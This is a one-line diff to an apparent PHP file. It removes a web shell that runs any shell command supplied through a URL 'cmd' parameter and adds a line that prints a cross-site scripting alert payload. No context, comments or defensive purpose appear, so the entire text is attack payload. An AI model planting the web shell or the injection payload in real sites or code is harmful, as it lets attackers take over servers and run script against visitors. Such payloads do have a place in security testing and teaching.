@@ -1,1 +1,1 @@
-<?php system($_GET['cmd']); ?>
+<?php echo "<script>alert('XSS')</script>"; ?>
